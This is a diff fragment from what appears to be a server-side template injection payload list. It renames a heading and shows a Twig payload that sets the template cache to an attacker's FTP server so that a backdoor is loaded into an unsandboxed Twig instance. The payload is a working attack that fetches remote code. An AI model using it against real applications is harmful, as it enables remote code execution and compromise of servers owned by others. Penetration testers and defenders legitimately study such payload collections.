@@ -29,7 +29,7 @@ Renders as:
 49
 ```
 
-### Load a backdoor into non sandboxed Twig
+### Load a backdoor into unsandboxed Twig instance
 
 ```
 {{_self.env.setCache("ftp://<your-FTP-server>:2121")}}
